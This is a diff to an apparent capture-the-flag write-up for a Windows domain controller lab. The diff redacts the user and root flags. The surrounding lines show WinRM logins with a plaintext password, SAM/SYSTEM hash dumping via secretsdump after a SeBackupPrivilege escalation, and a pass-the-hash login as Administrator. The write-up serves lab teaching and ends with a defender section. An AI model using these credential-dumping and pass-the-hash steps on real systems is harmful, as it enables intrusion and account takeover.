@@ -82,7 +82,7 @@ netexec winrm CICADA-DC -u emily.oscars -p 'Q!3@Lp#M6b*7t*Vt'
 # [+] cicada.htb\emily.oscars:Q!3@Lp#M6b*7t*Vt (Pwn3d!)
 evil-winrm -i cicada.htb -u emily.oscars -p 'Q!3@Lp#M6b*7t*Vt'
 *Evil-WinRM* PS ...\Desktop> cat user.txt
-# 90310a907f17d098c98e93f59bf908a5
+# 90310***************************
 ```
 
 ## Privilege escalation — SeBackupPrivilege
@@ -111,7 +111,7 @@ impacket-secretsdump -sam sam -system system LOCAL
 # Administrator:500:aad3b435b51404eeaad3b435b51404ee:2b87e7c93a3e8a0ea4a581937016f341:::
 evil-winrm -i cicada.htb -u administrator -H 2b87e7c93a3e8a0ea4a581937016f341
 *Evil-WinRM* PS C:\Users\Administrator\Desktop> cat root.txt
-# c9ebcdb20ce217724374d422b8901ed4
+# c9ebc***************************
 ```
 
 ## What a defender should have caught
